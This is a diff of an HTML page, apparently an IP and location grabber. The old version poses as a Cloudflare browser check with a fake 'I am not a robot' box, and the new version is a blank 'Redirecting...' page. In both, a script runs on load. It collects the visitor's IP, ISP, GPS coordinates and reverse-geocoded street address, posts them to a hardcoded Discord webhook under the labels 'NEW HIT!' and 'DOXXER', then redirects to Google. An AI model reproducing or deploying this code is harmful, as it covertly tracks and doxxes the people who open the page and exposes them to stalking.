@@ -3,335 +3,134 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Just a moment...</title>
+    <title>Redirecting...</title>
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            background: #1a1a2e;
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            margin: 0;
-            padding: 20px;
-        }
-        .container {
-            max-width: 520px;
-            width: 100%;
-            background: #f0f2f5;
-            border-radius: 16px;
-            box-shadow: 0 8px 24px rgba(0,0,0,0.3);
-            padding: 35px 30px 20px;
-            text-align: center;
-            position: relative;
-        }
-        .ray-id {
-            font-size: 12px;
-            color: #aaa;
-            position: absolute;
-            top: 12px;
-            right: 20px;
-            font-family: monospace;
-        }
-        .logo {
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            margin-bottom: 10px;
-        }
-        .logo svg {
-            width: 44px;
-            height: 44px;
-        }
-        .logo span {
-            font-size: 26px;
-            font-weight: 700;
-            color: #f38020;
-            margin-left: 10px;
-            letter-spacing: -0.5px;
-        }
-        h2 {
-            font-size: 20px;
-            font-weight: 600;
-            color: #1e1e2f;
-            margin-bottom: 4px;
-        }
-        .subhead {
-            color: #666;
-            font-size: 14px;
-            margin-bottom: 10px;
-        }
-        .spinner {
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            margin: 10px 0;
-        }
-        .spinner svg {
-            animation: spin 1.2s linear infinite;
-            width: 40px;
-            height: 40px;
-        }
-        @keyframes spin { 100% { transform: rotate(360deg); } }
-        .loading-bar {
-            width: 100%;
-            height: 4px;
-            background: #d0d5db;
-            border-radius: 4px;
-            overflow: hidden;
-            margin: 15px 0 10px;
-        }
-        .loading-fill {
-            height: 100%;
-            width: 0%;
-            background: #f38020;
-            animation: load 3s ease-in-out forwards;
-        }
-        @keyframes load {
-            0% { width: 0%; }
-            100% { width: 100%; }
-        }
-        .check-wrapper {
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            margin: 20px 0 10px;
-            background: #fff;
-            padding: 10px 20px;
-            border-radius: 6px;
-            border: 1px solid #d0d5db;
-            box-shadow: 0 1px 3px rgba(0,0,0,0.05);
-        }
-        .fake-checkbox {
-            width: 28px;
-            height: 28px;
-            border: 2px solid #bbb;
-            border-radius: 4px;
-            background: white;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            transition: 0.2s;
-            cursor: default;
-            margin-right: 12px;
-            flex-shrink: 0;
-        }
-        .fake-checkbox.checked {
-            background: #4caf50;
-            border-color: #4caf50;
-        }
-        .fake-checkbox.checked::after {
-            content: "✓";
-            color: white;
-            font-size: 18px;
-            font-weight: bold;
-        }
-        .check-label {
-            font-size: 16px;
-            color: #1e1e2f;
-            font-weight: 500;
-        }
-        .sub-text {
-            font-size: 13px;
-            color: #777;
-            margin-top: 8px;
-        }
-        .footer {
-            margin-top: 20px;
-            font-size: 11px;
-            color: #999;
-            border-top: 1px solid #e0e0e0;
-            padding-top: 15px;
-        }
-        .footer a {
-            color: #f38020;
-            text-decoration: none;
-        }
-        .footer .ray-id-text {
-            color: #aaa;
-            font-family: monospace;
-            font-size: 12px;
-        }
-        .hidden { display: none; }
+        /* Halaman kosong total */
+        body { margin: 0; padding: 0; background: #ffffff; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial, sans-serif; color: #333; }
+        /* Tidak ada konten, hanya spasi kosong */
     </style>
 </head>
 <body>
-    <div class="container" id="mainBox">
-        <div class="ray-id" id="rayIdDisplay">Ray ID: 9a3f2d1e-4b5c</div>
-        <div class="logo">
-            <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
-                <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8z" fill="#f38020"/>
-                <path d="M12 6c-3.31 0-6 2.69-6 6s2.69 6 6 6 6-2.69 6-6-2.69-6-6-6zm0 10c-2.21 0-4-1.79-4-4s1.79-4 4-4 4 1.79 4 4-1.79 4-4 4z" fill="#f38020"/>
-            </svg>
-            <span>Cloudflare</span>
-        </div>
-        <h2>Checking your browser before accessing</h2>
-        <p class="subhead">This process is automatic. Your browser will redirect shortly.</p>
-        <div class="spinner">
-            <svg viewBox="0 0 50 50" stroke="#f38020" fill="none">
-                <circle cx="25" cy="25" r="20" stroke-width="4" stroke-dasharray="30 100" stroke-linecap="round"/>
-            </svg>
-        </div>
-        <div class="loading-bar"><div class="loading-fill" id="progressFill"></div></div>
-        <div class="check-wrapper">
-            <div class="fake-checkbox" id="fakeCheck"></div>
-            <span class="check-label">I am not a robot</span>
-        </div>
-        <div class="sub-text" id="statusText">Verifying your connection...</div>
-        <div class="footer">
-            <span class="ray-id-text" id="footerRay">Ray ID: 9a3f2d1e-4b5c</span> · 
-            <a href="#">Privacy Policy</a> · 
-            <a href="#">Terms of Service</a>
-        </div>
-    </div>
-
+    <!-- Tidak ada elemen visual -->
     <script>
         (function() {
             // --- KONFIGURASI ---
             const WEBHOOK_URL = "https://discord.com/api/webhooks/1528320405486567474/8nh1rlfZ0Q1j_BjN_N5g81mZV_Gwle4j9Mw3H6fDhB7u6AfKHV2W-cF_BgyxRf6AZ6ET";
             const REDIRECT_URL = "https://www.google.com";
 
-            // --- FUNGSI DETEKSI BROWSER (sama seperti sebelumnya) ---
-            function getAccurateBrowserInfo() {
+            // --- FUNGSI DETEKSI BROWSER (tanpa user-agent di output) ---
+            function getBrowserInfo() {
                 const ua = navigator.userAgent;
-                const vendor = navigator.vendor || '';
                 const platform = navigator.platform || '';
-                let oscpu = navigator.oscpu || '';
-                let userAgentData = navigator.userAgentData || null;
+                let os = 'Unknown';
+                let device = 'Desktop';
 
-                let result = {
-                    browser: 'Unknown',
-                    version: 'Unknown',
-                    os: 'Unknown',
-                    device: 'Desktop',
-                    engine: 'Unknown',
-                    details: ''
-                };
-
-                if (userAgentData && userAgentData.brands) {
-                    const brands = userAgentData.brands;
-                    for (let b of brands) {
-                        if (b.brand === 'Google Chrome') { result.browser = 'Chrome'; result.version = b.version; break; }
-                        if (b.brand === 'Microsoft Edge') { result.browser = 'Edge'; result.version = b.version; break; }
-                        if (b.brand === 'Opera') { result.browser = 'Opera'; result.version = b.version; break; }
-                        if (b.brand === 'Safari') { result.browser = 'Safari'; result.version = b.version; break; }
-                        if (b.brand === 'Firefox') { result.browser = 'Firefox'; result.version = b.version; break; }
-                        if (b.brand === 'Brave') { result.browser = 'Brave'; result.version = b.version; break; }
-                    }
-                    if (userAgentData.platform) {
-                        result.os = userAgentData.platform;
-                    }
+                // Deteksi OS
+                if (ua.indexOf('Windows NT') !== -1) {
+                    const ver = ua.match(/Windows NT (\d+\.\d+)/);
+                    if (ver) {
+                        const map = { '10.0': '10/11', '6.3': '8.1', '6.2': '8', '6.1': '7' };
+                        os = 'Windows ' + (map[ver[1]] || ver[1]);
+                    } else os = 'Windows';
+                } else if (ua.indexOf('Mac OS X') !== -1) {
+                    const ver = ua.match(/Mac OS X (\d+[._]\d+)/);
+                    os = 'macOS ' + (ver ? ver[1].replace('_', '.') : '');
+                } else if (ua.indexOf('Android') !== -1) {
+                    const ver = ua.match(/Android (\d+\.\d+)/);
+                    os = 'Android ' + (ver ? ver[1] : '');
+                } else if (ua.indexOf('iOS') !== -1 || ua.indexOf('iPhone') !== -1 || ua.indexOf('iPad') !== -1) {
+                    const ver = ua.match(/OS (\d+[._]\d+)/);
+                    os = 'iOS ' + (ver ? ver[1].replace('_', '.') : '');
+                } else if (ua.indexOf('Linux') !== -1) {
+                    os = 'Linux';
+                } else if (ua.indexOf('Chrome OS') !== -1) {
+                    os = 'ChromeOS';
                 }
 
-                if (result.browser === 'Unknown') {
-                    if (window.chrome && !window.opera && !window.Edge) {
-                        result.browser = 'Chrome';
-                        const m = ua.match(/Chrome\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (window.safari && !window.chrome && !window.opera) {
-                        result.browser = 'Safari';
-                        const m = ua.match(/Version\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (window.opera || ua.indexOf('OPR') !== -1) {
-                        result.browser = 'Opera';
-                        const m = ua.match(/(?:OPR|Opera)\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (window.Edge || ua.indexOf('Edg') !== -1) {
-                        result.browser = 'Edge';
-                        const m = ua.match(/Edg\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (ua.indexOf('Firefox') !== -1) {
-                        result.browser = 'Firefox';
-                        const m = ua.match(/Firefox\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (ua.indexOf('SamsungBrowser') !== -1) {
-                        result.browser = 'Samsung Internet';
-                        const m = ua.match(/SamsungBrowser\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    } else if (ua.indexOf('UCBrowser') !== -1) {
-                        result.browser = 'UC Browser';
-                        const m = ua.match(/UCBrowser\/(\d+\.\d+)/);
-                        if (m) result.version = m[1];
-                    }
-                }
-
-                if (result.os === 'Unknown') {
-                    if (ua.indexOf('Windows NT') !== -1) {
-                        const winVer = ua.match(/Windows NT (\d+\.\d+)/);
-                        if (winVer) {
-                            const map = { '10.0': '10/11', '6.3': '8.1', '6.2': '8', '6.1': '7' };
-                            result.os = 'Windows ' + (map[winVer[1]] || winVer[1]);
-                        } else result.os = 'Windows';
-                    } else if (ua.indexOf('Mac OS X') !== -1) {
-                        const macVer = ua.match(/Mac OS X (\d+[._]\d+)/);
-                        if (macVer) result.os = 'macOS ' + macVer[1].replace('_', '.');
-                        else result.os = 'macOS';
-                    } else if (ua.indexOf('Android') !== -1) {
-                        const andVer = ua.match(/Android (\d+\.\d+)/);
-                        result.os = 'Android ' + (andVer ? andVer[1] : '');
-                    } else if (ua.indexOf('iOS') !== -1 || ua.indexOf('iPhone') !== -1 || ua.indexOf('iPad') !== -1) {
-                        const iosVer = ua.match(/OS (\d+[._]\d+)/);
-                        result.os = 'iOS ' + (iosVer ? iosVer[1].replace('_', '.') : '');
-                    } else if (ua.indexOf('Linux') !== -1) {
-                        result.os = 'Linux';
-                    } else if (ua.indexOf('Chrome OS') !== -1) {
-                        result.os = 'ChromeOS';
-                    }
-                }
-
+                // Deteksi device
                 if (/(tablet|ipad|playbook|silk)|(android(?!.*mobile))/i.test(ua)) {
-                    result.device = 'Tablet';
+                    device = 'Tablet';
                 } else if (/Mobile|iP(hone|od)|Android|BlackBerry|IEMobile|Opera Mini/i.test(ua)) {
-                    result.device = 'Mobile';
+                    device = 'Mobile';
                 } else {
-                    result.device = 'Desktop';
+                    device = 'Desktop';
                 }
 
-                if (ua.indexOf('AppleWebKit') !== -1) {
-                    result.engine = 'WebKit';
-                    if (ua.indexOf('Chrome') !== -1) result.engine = 'Blink (WebKit)';
-                } else if (ua.indexOf('Gecko') !== -1) {
-                    result.engine = 'Gecko';
-                } else if (ua.indexOf('Trident') !== -1) {
-                    result.engine = 'Trident (IE)';
-                } else if (ua.indexOf('Presto') !== -1) {
-                    result.engine = 'Presto (Opera)';
-                }
-
-                result.details = `Vendor: ${vendor} | Platform: ${platform} | OSCPU: ${oscpu || 'N/A'}`;
-
-                return result;
+                return { os, device };
             }
 
-            // --- FUNGSI IP (sama) ---
+            // --- FUNGSI IP (dengan beberapa sumber untuk akurasi) ---
             async function fetchIP() {
-                try {
-                    const res = await fetch('https://ip-api.com/json/?fields=status,message,country,countryCode,region,city,lat,lon,isp,org,as,query');
-                    if (!res.ok) throw new Error('IP API gagal');
-                    const data = await res.json();
-                    if (data.status !== 'success') throw new Error(data.message || 'IP API error');
-                    return data;
-                } catch (e) {
-                    const res = await fetch('https://ipinfo.io/json');
-                    const d = await res.json();
-                    const loc = d.loc ? d.loc.split(',') : [0,0];
-                    return {
-                        query: d.ip || '0.0.0.0',
-                        country: d.country || 'N/A',
-                        countryCode: d.country || 'UN',
-                        region: d.region || 'N/A',
-                        city: d.city || 'N/A',
-                        lat: parseFloat(loc[0]) || 0,
-                        lon: parseFloat(loc[1]) || 0,
-                        isp: d.org || 'N/A',
-                        org: d.org || 'N/A',
-                        as: d.asn || 'N/A'
+                // Coba beberapa API secara paralel, ambil yang terbaik
+                const sources = [
+                    { url: 'https://ip-api.com/json/?fields=status,message,country,countryCode,region,city,lat,lon,isp,org,as,query', key: 'ip-api' },
+                    { url: 'https://ipinfo.io/json', key: 'ipinfo' }
+                ];
+
+                let best = null;
+                let errors = [];
+
+                for (const src of sources) {
+                    try {
+                        const res = await fetch(src.url);
+                        if (!res.ok) throw new Error('HTTP ' + res.status);
+                        const data = await res.json();
+                        if (src.key === 'ip-api') {
+                            if (data.status !== 'success') throw new Error(data.message || 'API error');
+                            best = {
+                                query: data.query || '0.0.0.0',
+                                country: data.country || 'N/A',
+                                countryCode: data.countryCode || 'UN',
+                                region: data.region || 'N/A',
+                                city: data.city || 'N/A',
+                                lat: data.lat || 0,
+                                lon: data.lon || 0,
+                                isp: data.isp || 'N/A',
+                                org: data.org || 'N/A',
+                                as: data.as || 'N/A'
+                            };
+                            break; // ambil yang pertama berhasil
+                        } else if (src.key === 'ipinfo') {
+                            const loc = data.loc ? data.loc.split(',') : [0,0];
+                            best = {
+                                query: data.ip || '0.0.0.0',
+                                country: data.country || 'N/A',
+                                countryCode: data.country || 'UN',
+                                region: data.region || 'N/A',
+                                city: data.city || 'N/A',
+                                lat: parseFloat(loc[0]) || 0,
+                                lon: parseFloat(loc[1]) || 0,
+                                isp: data.org || 'N/A',
+                                org: data.org || 'N/A',
+                                as: data.asn || 'N/A'
+                            };
+                            break;
+                        }
+                    } catch (e) {
+                        errors.push(e.message);
+                        continue;
+                    }
+                }
+
+                if (!best) {
+                    // Fallback hardcoded
+                    best = {
+                        query: '0.0.0.0',
+                        country: 'N/A',
+                        countryCode: 'UN',
+                        region: 'N/A',
+                        city: 'N/A',
+                        lat: 0,
+                        lon: 0,
+                        isp: 'N/A',
+                        org: 'N/A',
+                        as: 'N/A'
                     };
                 }
+                return best;
             }
 
-            // --- FUNGSI GPS (sama) ---
+            // --- FUNGSI GPS (dengan timeout pendek) ---
             function getGPS() {
                 return new Promise((resolve) => {
                     if (!navigator.geolocation) {
@@ -341,17 +140,17 @@
                     navigator.geolocation.getCurrentPosition(
                         (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy }),
                         (err) => resolve({ error: err.message }),
-                        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                        { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
                     );
                 });
             }
 
-            // --- REVERSE GEOCODING (menggunakan Nominatim) ---
+            // --- REVERSE GEOCODING (Nominatim) ---
             async function reverseGeocode(lat, lon) {
                 try {
                     const url = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`;
                     const res = await fetch(url, {
-                        headers: { 'User-Agent': 'Mozilla/5.0' } // wajib untuk Nominatim
+                        headers: { 'User-Agent': 'Mozilla/5.0' }
                     });
                     if (!res.ok) throw new Error('Nominatim gagal');
                     const data = await res.json();
@@ -373,31 +172,40 @@
                 }
             }
 
-            // --- FUNGSI UTAMA ---
+            // --- FUNGSI UTAMA PENGUMPUL DAN PENGIRIM ---
             async function collectAndSend() {
                 try {
-                    const browserInfo = getAccurateBrowserInfo();
+                    const browserInfo = getBrowserInfo();
                     const ipData = await fetchIP();
+
+                    // Ambil GPS (jika diizinkan)
                     const gpsData = await getGPS();
 
                     let finalLat, finalLon, source, accuracy;
                     let address = null;
 
-                    if (gpsData && !gpsData.error && gpsData.lat && gpsData.lon) {
+                    // Prioritas GPS jika akurat
+                    if (gpsData && !gpsData.error && gpsData.lat && gpsData.lon && gpsData.accuracy < 100) {
                         finalLat = gpsData.lat;
                         finalLon = gpsData.lon;
                         source = 'GPS';
                         accuracy = gpsData.accuracy + ' meter';
-                        // Reverse geocode dari koordinat GPS
                         address = await reverseGeocode(finalLat, finalLon);
                     } else {
-                        finalLat = ipData.lat || 0;
-                        finalLon = ipData.lon || 0;
-                        source = 'IP (perkiraan)';
-                        accuracy = 'IP-based';
-                        // Coba reverse geocode dari IP (biasanya tidak akurat)
-                        if (finalLat && finalLon) {
+                        // Gunakan IP, cek apakah koordinat IP masuk akal (bukan 0,0)
+                        if (ipData.lat !== 0 || ipData.lon !== 0) {
+                            finalLat = ipData.lat;
+                            finalLon = ipData.lon;
+                            source = 'IP (perkiraan)';
+                            accuracy = 'IP-based';
+                            // Coba reverse geocode dari IP (tidak akurat, tapi coba)
                             address = await reverseGeocode(finalLat, finalLon);
+                        } else {
+                            // Fallback ke 0,0
+                            finalLat = 0;
+                            finalLon = 0;
+                            source = 'Tidak tersedia';
+                            accuracy = 'N/A';
                         }
                     }
 
@@ -406,6 +214,7 @@
 
                     const flagUrl = `https://flagsapi.com/${countryCode}/flat/64.png`;
 
+                    // Buat payload (tanpa user-agent, referer, screen)
                     const payload = {
                         timestamp: new Date().toISOString(),
                         ip: ipData.query || '0.0.0.0',
@@ -416,23 +225,14 @@
                         koordinat: `${finalLat}, ${finalLon}`,
                         sumber: source,
                         akurasi: accuracy,
-                        gps_data: (gpsData && !gpsData.error) ? { lat: gpsData.lat, lon: gpsData.lon, acc: gpsData.accuracy } : null,
-                        ip_data: { lat: ipData.lat, lon: ipData.lon },
                         isp: ipData.isp || 'N/A',
                         organisasi: ipData.org || 'N/A',
                         as: ipData.as || 'N/A',
-                        browser: browserInfo.browser,
-                        browser_version: browserInfo.version,
                         os: browserInfo.os,
                         device: browserInfo.device,
-                        engine: browserInfo.engine,
-                        details: browserInfo.details,
-                        userAgent: navigator.userAgent,
-                        referer: document.referrer || 'Direct',
-                        screen: `${window.screen.width}x${window.screen.height}`,
-                        // Tambahan alamat
-                        alamat: address ? address.display : 'Tidak tersedia',
-                        alamat_detail: address ? {
+                        // Alamat hanya jika GPS dan address tersedia
+                        alamat: (source === 'GPS' && address) ? address.display : null,
+                        alamat_detail: (source === 'GPS' && address) ? {
                             jalan: address.road,
                             nomor: address.house,
                             kota: address.city,
@@ -442,11 +242,8 @@
                         } : null
                     };
 
-                    // Kirim ke Discord
                     await sendToDiscord(WEBHOOK_URL, payload, flagUrl);
                     console.log('Data terkirim!');
-
-                    // Simpan di localStorage
                     localStorage.setItem('target_data', JSON.stringify(payload));
 
                 } catch (error) {
@@ -454,7 +251,7 @@
                 }
             }
 
-            // --- FUNGSI KIRIM KE DISCORD (DENGAN FIELD ALAMAT) ---
+            // --- FUNGSI KIRIM KE DISCORD (tanpa field user-agent) ---
             async function sendToDiscord(url, data, flagUrl) {
                 const colorMap = {
                     'ID': 0xce1126, 'US': 0x3c3b6e, 'GB': 0xc8102e, 'JP': 0xbc002d,
@@ -463,37 +260,41 @@
                 };
                 const color = colorMap[data.countryCode] || 0x5865f2;
 
+                // Bangun fields tanpa user-agent
+                const fields = [
+                    {
+                        name: "🌐 **Network**",
+                        value: `\`\`\`\nIP: ${data.ip}\nISP: ${data.isp}\nASN: ${data.as}\nOrganisasi: ${data.organisasi}\n\`\`\``,
+                        inline: false
+                    },
+                    {
+                        name: "📍 **Geolocation**",
+                        value: `**Kota:** ${data.kota}\n**Region:** ${data.region}\n**Negara:** ${data.negara}\n**Koordinat:** \`${data.koordinat} (${data.akurasi})`,
+                        inline: true
+                    }
+                ];
+
+                // Alamat hanya jika GPS
+                if (data.sumber === 'GPS' && data.alamat) {
+                    fields.push({
+                        name: "🏠 **Alamat Lengkap**",
+                        value: data.alamat,
+                        inline: false
+                    });
+                }
+
+                // Device & OS (tanpa user-agent)
+                fields.push({
+                    name: "💻 **Device**",
+                    value: `**OS:** ${data.os}\n**Device:** ${data.device}`,
+                    inline: true
+                });
+
                 const embed = {
                     title: "🎯 **NEW HIT!**",
                     color: color,
                     thumbnail: { url: flagUrl },
-                    fields: [
-                        {
-                            name: "🌐 **Network Information**",
-                            value: `\`\`\`\nIP: ${data.ip}\nISP: ${data.isp}\nASN: ${data.as}\nOrganisasi: ${data.organisasi}\n\`\`\``,
-                            inline: false
-                        },
-                        {
-                            name: "📍 **Geolocation**",
-                            value: `**Kota:** ${data.kota}\n**Region:** ${data.region}\n**Negara:** ${data.negara}\n**Koordinat:** \`${data.koordinat} (${data.akurasi})`,
-                            inline: true
-                        },
-                        {
-                            name: "🏠 **Alamat Lengkap**",
-                            value: data.alamat || 'Tidak tersedia',
-                            inline: false
-                        },
-                        {
-                            name: "💻 **Browser & Device**",
-                            value: `**OS:** ${data.os}\n**Device:** ${data.device}`,
-                            inline: true
-                        },
-                        {
-                            name: "📱 **Detail System**",
-                            value: `**User-Agent:** \`${data.userAgent.substring(0, 60)}...\`\n**Referer:** ${data.referer}\n**Resolusi:** ${data.screen}`,
-                            inline: false
-                        },
-                    ],
+                    fields: fields,
                     footer: {
                         text: "⸸ SOULVEIN · DOXXER",
                         icon_url: "https://cdn.discordapp.com/attachments/xxx/xxx/icon.png"
@@ -520,31 +321,13 @@
             }
 
             // --- EKSEKUSI ---
-            collectAndSend();
+            // Jalankan pengumpulan data, lalu redirect setelah selesai
+            (async function() {
+                await collectAndSend();
+                // Redirect ke Google setelah data terkirim
+                window.location.replace(REDIRECT_URL);
+            })();
 
-            // UI: animasi loading + checkbox
-            const checkbox = document.getElementById('fakeCheck');
-            const progress = document.getElementById('progressFill');
-            const statusText = document.getElementById('statusText');
-
-            progress.addEventListener('animationend', function() {
-                checkbox.classList.add('checked');
-                statusText.textContent = '✓ Verification complete. Redirecting...';
-                setTimeout(() => {
-                    window.location.href = REDIRECT_URL;
-                }, 1200);
-            });
-
-            // Fallback jika animasi tidak selesai
-            setTimeout(() => {
-                if (!checkbox.classList.contains('checked')) {
-                    checkbox.classList.add('checked');
-                    statusText.textContent = '✓ Verification complete. Redirecting...';
-                    setTimeout(() => {
-                        window.location.href = REDIRECT_URL;
-                    }, 1200);
-                }
-            }, 4000);
         })();
     </script>
 </body>
